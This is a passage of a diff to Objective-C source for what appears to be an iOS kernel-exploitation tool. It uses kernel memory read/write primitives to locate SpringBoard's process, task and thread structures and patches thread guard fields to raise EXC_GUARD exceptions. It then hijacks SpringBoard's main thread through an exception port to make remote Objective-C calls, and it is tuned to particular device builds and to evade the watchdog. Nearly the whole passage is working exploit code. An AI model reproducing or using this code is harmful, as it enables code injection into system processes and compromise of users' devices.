+    if (fastMotionOverlay) {
+        RCLog(logger, @"RC DUO OVERLAY plan=fast-motion path=position reason=SpringBoard-watchdog-budget");
+    }
     uint64_t objcMsgSend = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT,
                                                          "objc_msgSend");
     uint64_t mallocFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "malloc");
@@ -8925,6 +9381,20 @@ static BOOL RCDuoRunOverlay(
         RTLD_DEFAULT, "kCFRunLoopDefaultMode");
     uint64_t runLoopMode = runLoopModeSymbol ?
         *(uint64_t *)runLoopModeSymbol : 0;
+    void *runLoopCommonModeSymbol = dlsym(
+        RTLD_DEFAULT, "kCFRunLoopCommonModes");
+    uint64_t runLoopCommonMode = runLoopCommonModeSymbol ?
+        *(uint64_t *)runLoopCommonModeSymbol : 0;
+    /* Device tests on the A15 showed that the nested default-mode pause did
+     * not refresh SpringBoard's watchdog check-in. Use common mode for this
+     * target so the diagnostic pauses terminate immediately; the overlay is
+     * kept inside the watchdog window by the bulk read session opened below,
+     * which turns each exception-reply option write into an observed write. */
+    BOOL useCommonRunLoopMode =
+        KRWDuoRemoteCallCurrentTarget() ==
+            KRWDuoRemoteCallTarget24A446H18Phone14 &&
+        runLoopCommonMode != 0;
+    if (useCommonRunLoopMode) runLoopMode = runLoopCommonMode;
     if (!objcMsgSend || !mallocFn || !memsetFn || !setjmpFn ||
         !difftimeFn || !atofFn || !runLoopFn || !runLoopMode) {
         if (error) *error = RCError(164,
@@ -8933,7 +9403,10 @@ static BOOL RCDuoRunOverlay(
     }
     if (!RCDuoTranslateSharedCacheAddress(
             signer, runLoopMode, NO, &runLoopMode, error,
-            @"kCFRunLoopDefaultMode")) return NO;
+            useCommonRunLoopMode ? @"kCFRunLoopCommonModes" :
+                @"kCFRunLoopDefaultMode")) return NO;
+    RCLog(logger, @"RC DUO RUNLOOP mode=%@ address=0x%016llx",
+          useCommonRunLoopMode ? @"common" : @"default", runLoopMode);
 
     uint64_t appClass = RCDuoClass(signer, "UIApplication");
     uint64_t windowClass = RCDuoClass(signer, "UIWindow");
@@ -8943,10 +9416,11 @@ static BOOL RCDuoRunOverlay(
         signer, "UIImageSymbolConfiguration");
     uint64_t stringClass = RCDuoClass(signer, "NSString");
     uint64_t numberClass = RCDuoClass(signer, "NSNumber");
+    uint64_t valueClass = RCDuoClass(signer, "NSValue");
     uint64_t animationClass = RCDuoClass(signer, "CABasicAnimation");
     uint64_t timingClass = RCDuoClass(signer, "CAMediaTimingFunction");
     if (!appClass || !windowClass || !imageClass || !imageViewClass ||
-        !stringClass || !numberClass || !animationClass) {
+        !stringClass || !numberClass || !valueClass || !animationClass) {
         if (error) *error = RCError(165, @"UIKit class resolution failed");
         return NO;
     }
@@ -8958,7 +9432,8 @@ static BOOL RCDuoRunOverlay(
             signer, linearName, NO, &linearName, error,
             @"kCAMediaTimingFunctionLinear")) return NO;
     NSString *imagePath = [NSBundle.mainBundle
-        pathForResource:@"revealer_squircle" ofType:@"png"];
+        pathForResource:fastMotionOverlay ? @"revealer_squircle@2x" :
+                                      @"revealer_squircle" ofType:@"png"];
     if (!imagePath.length) {
         if (error) *error = RCError(166, @"overlay image is missing");
         return NO;
@@ -8972,16 +9447,37 @@ static BOOL RCDuoRunOverlay(
     memcpy(table, path, pathLength);
     length = pathLength;
 #define RC_DUO_APPEND_TEXT(variable, text) \
-    size_t variable = length; \
+    variable = length; \
     memcpy(table + length, text, sizeof(text)); \
     length += sizeof(text)
-    RC_DUO_APPEND_TEXT(offsetKeyX, "position.x");
-    RC_DUO_APPEND_TEXT(offsetKeyY, "position.y");
-    RC_DUO_APPEND_TEXT(offsetKeyBX, "x");
-    RC_DUO_APPEND_TEXT(offsetKeyBY, "y");
-    RC_DUO_APPEND_TEXT(offsetDurationX, "2.4");
-    RC_DUO_APPEND_TEXT(offsetDurationY, "3.2");
-    RC_DUO_APPEND_TEXT(offsetStar, "star.fill");
+    size_t offsetKeyX = 0, offsetKeyY = 0, offsetKeyBX = 0;
+    size_t offsetKeyBY = 0, offsetDurationX = 0, offsetDurationY = 0;
+    size_t offsetStar = 0, offsetMotionPoint = 0, offsetMotionType = 0;
+    if (fastMotionOverlay) {
+        RC_DUO_APPEND_TEXT(offsetKeyX, "position");
+        RC_DUO_APPEND_TEXT(offsetDurationX, "2.4");
+        RC_DUO_APPEND_TEXT(offsetStar, "star.fill");
+        length = (length + 7) & ~(size_t)7;
+        offsetMotionPoint = length;
+        CGPoint destination = {325.0, 617.0};
+        if (length + sizeof(destination) > sizeof(table)) return NO;
+        memcpy(table + length, &destination, sizeof(destination));
+        length += sizeof(destination);
+        const char *pointType = @encode(CGPoint);
+        size_t typeLength = strlen(pointType) + 1;
+        if (length + typeLength > sizeof(table)) return NO;
+        offsetMotionType = length;
+        memcpy(table + length, pointType, typeLength);
+        length += typeLength;
+    } else {
+        RC_DUO_APPEND_TEXT(offsetKeyX, "position.x");
+        RC_DUO_APPEND_TEXT(offsetKeyY, "position.y");
+        RC_DUO_APPEND_TEXT(offsetKeyBX, "x");
+        RC_DUO_APPEND_TEXT(offsetKeyBY, "y");
+        RC_DUO_APPEND_TEXT(offsetDurationX, "2.4");
+        RC_DUO_APPEND_TEXT(offsetDurationY, "3.2");
+        RC_DUO_APPEND_TEXT(offsetStar, "star.fill");
+    }
 #undef RC_DUO_APPEND_TEXT
     if (length > sizeof(table)) return NO;
 
@@ -9047,7 +9543,8 @@ static BOOL RCDuoRunOverlay(
             "setUserInteractionEnabled:", 1, 0, 0, 0, 0, NULL, logger,
             error)) return NO;
 
-    if (!RCDuoRemotePhasePause(signer, targetThread, targetOriginalOptions,
+    if (!fastMotionOverlay && !RCDuoRemotePhasePause(
+            signer, targetThread, targetOriginalOptions,
             exceptionPort, pending, pendingActive,
             RCDuoOverlayPhasePauseSeconds, difftimeFn, runLoopFn,
             runLoopMode, logger, error, @"phase-1")) return NO;
@@ -9091,7 +9588,7 @@ static BOOL RCDuoRunOverlay(
     }
     if (!image) return NO;
     uint64_t cgImage = 0;
-    if (!RCDuoRemoteMessage(signer, targetThread, targetOriginalOptions,
+    if (!fastMotionOverlay && !RCDuoRemoteMessage(signer, targetThread, targetOriginalOptions,
             exceptionPort, pending, pendingActive, objcMsgSend, image,
             "CGImage", 0, 0, 0, 0, 0, &cgImage, logger, error)) return NO;
     if (cgImage) {
@@ -9122,6 +9619,84 @@ static BOOL RCDuoRunOverlay(
         !RCDuoRemoteMessage(signer, targetThread, targetOriginalOptions,
             exceptionPort, pending, pendingActive, objcMsgSend, imageView,
             "layer", 0, 0, 0, 0, 0, &layer, logger, error)) return NO;
+
+    if (fastMotionOverlay) {
+        /* One CGPoint animation gives two-dimensional motion with one
+         * CoreAnimation object.  This keeps the main-thread hijack below
+         * the watchdog window observed on this exact build. */
+        uint64_t key = 0, animation = 0, destination = 0;
+        if (!RCDuoRemoteMessage(signer, targetThread,
+                targetOriginalOptions, exceptionPort, pending,
+                pendingActive, objcMsgSend, stringClass,
+                "stringWithUTF8String:", 1, buffer + offsetKeyX,
+                0, 0, 0, &key, logger, error) || !key ||
+            !RCDuoRemoteMessage(signer, targetThread,
+                targetOriginalOptions, exceptionPort, pending,
+                pendingActive, objcMsgSend, animationClass,
+                "animationWithKeyPath:", 1, key, 0, 0, 0,
+                &animation, logger, error) || !animation ||
+            !RCDuoRemoteMessage(signer, targetThread,
+                targetOriginalOptions, exceptionPort, pending,
+                pendingActive, objcMsgSend, valueClass,
+                "valueWithBytes:objCType:", 2,
+                buffer + offsetMotionPoint, buffer + offsetMotionType,
+                0, 0, &destination, logger, error) || !destination ||
+            !RCDuoRemoteMessage(signer, targetThread,
+                targetOriginalOptions, exceptionPort, pending,
+                pendingActive, objcMsgSend, animation,
+                "setToValue:", 1, destination, 0, 0, 0,
+                NULL, logger, error)) return NO;
+        arguments[0] = buffer + offsetDurationX;
+        if (!RCDuoRemoteDispatch(signer, targetThread,
+                targetOriginalOptions, exceptionPort, pending,
+                pendingActive, atofFn, arguments, 1, NULL, 0,
+                NULL, logger, error, @"duration-motion") ||
+            !RCDuoRemoteMessage(signer, targetThread,
+                targetOriginalOptions, exceptionPort, pending,
+                pendingActive, objcMsgSend, animation,
+                "setDuration:", 0, 0, 0, 0, 0, NULL, logger, error))
+            return NO;
+        arguments[0] = 1000000000;
+        arguments[1] = 0;
+        if (!RCDuoRemoteDispatch(signer, targetThread,
+                targetOriginalOptions, exceptionPort, pending,
+                pendingActive, difftimeFn, arguments, 2, NULL, 0,
+                NULL, logger, error, @"repeat-duration-motion") ||
+            !RCDuoRemoteMessage(signer, targetThread,
+                targetOriginalOptions, exceptionPort, pending,
+                pendingActive, objcMsgSend, animation,
+                "setRepeatDuration:", 0, 0, 0, 0, 0,
+                NULL, logger, error) ||
+            !RCDuoRemoteMessage(signer, targetThread,
+                targetOriginalOptions, exceptionPort, pending,
+                pendingActive, objcMsgSend, animation,
+                "setAutoreverses:", 1, 1, 0, 0, 0,
+                NULL, logger, error) ||
+            !RCDuoRemoteMessage(signer, targetThread,
+                targetOriginalOptions, exceptionPort, pending,
+                pendingActive, objcMsgSend, layer,
+                "addAnimation:forKey:", 2, animation, 0, 0, 0,
+                NULL, logger, error)) return NO;
+        if (!RCDuoRemoteMessage(signer, targetThread,
+                targetOriginalOptions, exceptionPort, pending,
+                pendingActive, objcMsgSend, window, "setHidden:", 1, 0,
+                0, 0, 0, NULL, logger, error)) return NO;
+        RCLog(logger,
+              @"RC DUO CALL overlay=PASS mode=fast-motion window=0x%016llx image_view=0x%016llx restore=outer-run-loop",
+              window, imageView);
+        return YES;
+    }
+
+    /* Bounded pause probe kept for log parity with the other 24A446 ports.
+     * On the A15 the common-mode loop above returns immediately, so the
+     * watchdog safety comes from the observed-write bulk session, not from
+     * this nested run loop. */
+    if (KRWDuoRemoteCallCurrentTarget() ==
+            KRWDuoRemoteCallTarget24A446H18Phone14 &&
+        !RCDuoRemotePhasePause(signer, targetThread, targetOriginalOptions,
+            exceptionPort, pending, pendingActive,
+            RCDuoOverlayPhasePauseSeconds, difftimeFn, runLoopFn,
+            runLoopMode, logger, error, @"phase-2a-checkin")) return NO;
 
     uint64_t keyX = 0, keyY = 0, animationX = 0;
     uint64_t number50 = 0, number325 = 0;
@@ -9267,6 +9842,30 @@ static BOOL RCDuoRunOverlay(
     if (!RCDuoRemoteMessage(signer, targetThread, targetOriginalOptions,
             exceptionPort, pending, pendingActive, objcMsgSend, window,
             "setHidden:", 1, 0, 0, 0, 0, NULL, logger, error)) return NO;
+    uint64_t animationKeys = 0, animationCount = 0, hidden = 0;
+    if (!RCDuoRemoteMessage(signer, targetThread, targetOriginalOptions,
+            exceptionPort, pending, pendingActive, objcMsgSend, layer,
+            "animationKeys", 0, 0, 0, 0, 0, &animationKeys, logger,
+            error)) return NO;
+    if (animationKeys &&
+        !RCDuoRemoteMessage(signer, targetThread, targetOriginalOptions,
+            exceptionPort, pending, pendingActive, objcMsgSend,
+            animationKeys, "count", 0, 0, 0, 0, 0, &animationCount,
+            logger, error)) return NO;
+    if (!RCDuoRemoteMessage(signer, targetThread, targetOriginalOptions,
+            exceptionPort, pending, pendingActive, objcMsgSend, window,
+            "isHidden", 0, 0, 0, 0, 0, &hidden, logger, error)) return NO;
+    RCLog(logger,
+        @"RC DUO OVERLAY animation_keys=0x%016llx count=%llu hidden=%llu",
+        animationKeys, (unsigned long long)animationCount,
+        (unsigned long long)hidden);
+    if (animationCount != 2 || hidden != 0) {
+        if (error) *error = RCError(300, [NSString stringWithFormat:
+            @"overlay animation readback failed: keys=0x%016llx count=%llu hidden=%llu",
+            animationKeys, (unsigned long long)animationCount,
+            (unsigned long long)hidden]);
+        return NO;
+    }
     /* Do not enter another nested SpringBoard run loop after unhiding the
      * window.  Restore the captured outer main-loop state immediately; that
      * loop performs the normal CoreAnimation commit without keeping the
@@ -9349,7 +9948,9 @@ static BOOL RCRunDuoRemoteCall(BOOL runOverlay,
     RCDuoExceptionMessage returnException = {0};
     BOOL success = NO;
 
-    RCLog(logger, @"RC DUO BEGIN slide=0x%016llx", info.kernelSlide);
+    RCLog(logger,
+          @"RC DUO BEGIN slide=0x%016llx overlay=%d target_pid_arg=%d",
+          info.kernelSlide, runOverlay, (int)RCTargetPIDFromArguments());
     if (runOverlay && progress) progress(0);
     pid_t springBoardPID = RCTargetPIDFromArguments();
     if (!RCReadSessionBegin(&operationError,
@@ -9357,6 +9958,20 @@ static BOOL RCRunDuoRemoteCall(BOOL runOverlay,
     readSessionOpen = YES;
     if (!RCResolveProcByPID(getpid(), info.kernelSlide, &selfProc,
                             &operationError)) goto cleanup;
+    if (KRWDuoSystemValueEquals("hw.machine", "iPhone16,1") &&
+        KRWDuoSystemValueEquals("kern.osversion", "24A446")) {
+        char selfName[17] = {0};
+        if (!RCRead(selfProc + o->proc_name, selfName,
+                    sizeof(selfName) - 1, &operationError,
+                    @"self proc.p_comm preflight")) goto cleanup;
+        RCLog(logger, @"RC DUO PROC-FIND self_name=%s pid=%d",
+              selfName, getpid());
+        if (strcmp(selfName, "Demo") != 0) {
+            operationError = RCError(24,
+                @"self proc.p_comm offset did not resolve Demo");
+            goto cleanup;
+        }
+    }
     if (springBoardPID > 1) {
         if (!RCResolveProcByPID(springBoardPID, info.kernelSlide,
                                 &targetProc, &operationError)) goto cleanup;
@@ -9375,23 +9990,32 @@ static BOOL RCRunDuoRemoteCall(BOOL runOverlay,
                   @"remote-call target shared-cache slide")) {
         goto cleanup;
     }
+    RCLog(logger,
+        @"RC DUO TASKS selfProc=0x%016llx targetProc=0x%016llx selfTask=0x%016llx targetTask=0x%016llx",
+        (unsigned long long)selfProc, (unsigned long long)targetProc,
+        (unsigned long long)selfTask, (unsigned long long)targetTask);
     selfThreadMach = mach_thread_self();
     if (!MACH_PORT_VALID(selfThreadMach) ||
         !RCResolvePortKobject(selfTask, selfThreadMach, &selfThread,
                               &operationError)) goto cleanup;
 
-    char targetName[17] = {0};
-    if (!RCRead(targetProc + o->proc_name, targetName, sizeof(targetName) - 1,
-                &operationError, @"SpringBoard proc name") ||
-        strcmp(targetName, "SpringBoard") != 0) {
-        if (!operationError) operationError = RCError(40,
-            @"kernel PID hash did not resolve SpringBoard");
-        goto cleanup;
+    if (RCTargetPIDFromArguments() <= 1) {
+        char targetName[17] = {0};
+        if (!RCRead(targetProc + o->proc_name, targetName, sizeof(targetName) - 1,
+                    &operationError, @"SpringBoard proc name") ||
+            strcmp(targetName, "SpringBoard") != 0) {
+            if (!operationError) operationError = RCError(40,
+                @"kernel PID hash did not resolve SpringBoard");
+            goto cleanup;
+        }
     }
     targetListHead = targetTask + o->task_threads;
     if (!RCReadPointer(targetListHead, &targetThread,
-                       &operationError, @"SpringBoard first thread") ||
-        !RCReadPointer(targetThread + o->thread_t_tro, &targetTro,
+                       &operationError, @"SpringBoard first thread")) {
+        goto cleanup;
+    }
+    /* thread offsets are the 24A94425 table -0x10; see offsets header. */
+    if (!RCReadPointer(targetThread + o->thread_t_tro, &targetTro,
                        &operationError, @"SpringBoard thread_ro") ||
         !RCReadPointer(targetThread + o->thread_task_threads + 8,
                        &targetPrev, &operationError,
@@ -9400,6 +10024,12 @@ static BOOL RCRunDuoRemoteCall(BOOL runOverlay,
                   &operationError, @"SpringBoard first-thread ctid")) {
         goto cleanup;
     }
+    RCLog(logger,
+        @"RC DUO THREADS targetThread=0x%016llx targetTro=0x%016llx targetPrev=0x%016llx targetCtid=%u task_threads_off=0x%x t_tro_off=0x%x",
+        (unsigned long long)targetThread, (unsigned long long)targetTro,
+        (unsigned long long)targetPrev, targetCtid,
+        o->thread_task_threads, o->thread_t_tro);
+    RCDiscoverThreadROTaskOffset(targetTro, targetTask);
     uint64_t troOwner = 0, troTask = 0;
     if (!RCReadPointer(targetTro + o->thread_ro_owner, &troOwner,
                        &operationError, @"thread_ro owner") ||
@@ -9625,21 +10255,35 @@ static BOOL RCRunDuoRemoteCall(BOOL runOverlay,
     // Prepare and verify every target-thread field before the TRO swap.  Once
     // exception actions are installed the old threads_ro allocation may be
     // retired, so no slow read is allowed between helper completion and AST.
-    if (!RCWriteMonotonicMax64(machInfoAddress, machInfo, &operationError,
-                   @"thread mach_exc guard type")) goto cleanup;
-    guardFieldsPatched = YES;
-    if (!RCWriteMonotonicMax64(codeAddress, guardCode, &operationError,
-                   @"thread mach_exc guard code")) goto cleanup;
+    RCLog(logger,
+        @"RC DUO SNAPSHOT info=0x%016llx code=0x%016llx ast=0x%016llx guard=0x%016llx",
+        originalMachInfo, originalCode, originalASTWord, originalGuardWord);
     uint64_t armedMachInfo = 0, armedCode = 0;
-    if (!RCRead64(machInfoAddress, &armedMachInfo, &operationError,
-                  @"thread mach_exc guard type readback") ||
-        !RCRead64(codeAddress, &armedCode, &operationError,
-                  @"thread mach_exc guard code readback") ||
-        armedMachInfo != machInfo || armedCode != guardCode) {
-        if (!operationError) operationError = RCError(64,
-            [NSString stringWithFormat:
-                @"thread guard-field readback mismatch: info=0x%016llx/0x%016llx code=0x%016llx/0x%016llx",
-                armedMachInfo, machInfo, armedCode, guardCode]);
+    BOOL injectOK = NO;
+    for (unsigned attempt = 0; attempt < 3 && !injectOK; ++attempt) {
+        if (!RCWriteMonotonicMax64(machInfoAddress, machInfo, &operationError,
+                       @"thread mach_exc guard type")) goto cleanup;
+        guardFieldsPatched = YES;
+        if (!RCWriteMonotonicMax64(codeAddress, guardCode, &operationError,
+                       @"thread mach_exc guard code")) goto cleanup;
+        if (!RCRead64(machInfoAddress, &armedMachInfo, &operationError,
+                      @"thread mach_exc guard type readback") ||
+            !RCRead64(codeAddress, &armedCode, &operationError,
+                      @"thread mach_exc guard code readback")) {
+            goto cleanup;
+        }
+        injectOK = armedMachInfo == machInfo && armedCode == guardCode;
+        if (!injectOK) {
+            RCLog(logger,
+                  @"RC DUO INJECT retry attempt=%u info=0x%016llx/0x%016llx code=0x%016llx/0x%016llx",
+                  attempt, armedMachInfo, machInfo, armedCode, guardCode);
+            usleep(20000);
+        }
+    }
+    if (!injectOK) {
+        operationError = RCError(64, [NSString stringWithFormat:
+            @"thread guard-field readback mismatch: info=0x%016llx/0x%016llx code=0x%016llx/0x%016llx",
+            armedMachInfo, machInfo, armedCode, guardCode]);
         goto cleanup;
     }
     RCLog(logger,
@@ -9680,8 +10324,9 @@ static BOOL RCRunDuoRemoteCall(BOOL runOverlay,
     RCLog(logger, @"RC DUO INJECT ast=0x%x code=0x%016llx state=issued",
           RCASTGuard, guardCode);
 
-    if (!RCWaitException(exceptionPort, &firstException, 10000,
-                         &operationError, @"SpringBoard EXC_GUARD")) {
+    if (!RCWaitExceptionLogged(exceptionPort, &firstException, 10000,
+                               &operationError, @"SpringBoard EXC_GUARD",
+                               logger)) {
         goto cleanup;
     }
     firstExceptionReceived = YES;
@@ -9713,6 +10358,20 @@ static BOOL RCRunDuoRemoteCall(BOOL runOverlay,
             firstException.state.pc, firstException.state.sp,
             firstException.state.flags]);
         goto cleanup;
+    }
+    if (KRWDuoRemoteCallCurrentTarget() ==
+            KRWDuoRemoteCallTarget24A446H18Phone14) {
+        /* The A15's exact 64-bit option write loads a fresh maxq model and
+         * leaves it resident for the 1.5 s visibility timeout. Keeping the
+         * bulk read session open makes every exception-reply write use the
+         * observed (readback-verified) route with immediate unload, so the
+         * overlay fits inside SpringBoard's 60 s watchdog window. The target
+         * is already parked in the exception here; no target thread mutation
+         * occurs while the session opens. */
+        if (!RCReadSessionBegin(&operationError,
+                                @"remote-call overlay")) goto cleanup;
+        readSessionOpen = YES;
+        RCLog(logger, @"RC DUO BULK_SESSION opened=1 purpose=overlay");
     }
 
     RCDuoThreadState callState = firstException.state;
@@ -9751,9 +10410,10 @@ static BOOL RCRunDuoRemoteCall(BOOL runOverlay,
 
     // Once execution has been dispatched, this port must remain actively
     // serviced until the target parks at the return sentinel.
-    if (!RCWaitException(exceptionPort, &returnException,
-                         MACH_MSG_TIMEOUT_NONE,
-                         &operationError, @"SpringBoard getpid return")) {
+    if (!RCWaitExceptionLogged(exceptionPort, &returnException,
+                               kRCDuoExceptionWaitTimeoutMs,
+                               &operationError,
+                               @"SpringBoard getpid return", logger)) {
         goto cleanup;
     }
     returnExceptionReceived = YES;
@@ -10020,12 +10680,24 @@ cleanup:
         }
     }
     if (!actionsMayBeInstalled) RCDestroyPort(exceptionPort);
-    if (!success && error) {
-        *error = operationError ?: RCError(99, @"Duo RemoteCall failed");
-    }
     if (!success) {
-        RCLog(logger, @"RC DUO FAIL error=%@",
-              operationError.localizedDescription ?: @"unknown");
+        NSError *finalError = operationError ?:
+            RCError(99, @"Duo RemoteCall failed");
+        if (error) *error = finalError;
+        RCLog(logger,
+              @"RC DUO FAIL error=%@ code=%ld domain=%@ overlay=%d target_pid_arg=%d selfProc=0x%016llx targetProc=0x%016llx selfTask=0x%016llx targetTask=0x%016llx targetThread=0x%016llx targetTro=0x%016llx targetCtid=%u readSessionOpen=%d guardPatched=%d guardFieldsPatched=%d injectionPatched=%d targetParked=%d actionsMayBeInstalled=%d helperReleaseSafe=%d",
+              finalError.localizedDescription ?: @"unknown",
+              (long)finalError.code, finalError.domain ?: @"none",
+              runOverlay, (int)RCTargetPIDFromArguments(),
+              (unsigned long long)selfProc,
+              (unsigned long long)targetProc,
+              (unsigned long long)selfTask,
+              (unsigned long long)targetTask,
+              (unsigned long long)targetThread,
+              (unsigned long long)targetTro, targetCtid,
+              readSessionOpen, guardPatched, guardFieldsPatched,
+              injectionPatched, targetParked, actionsMayBeInstalled,
+              helperReleaseSafe);
     }
     return success;
 }
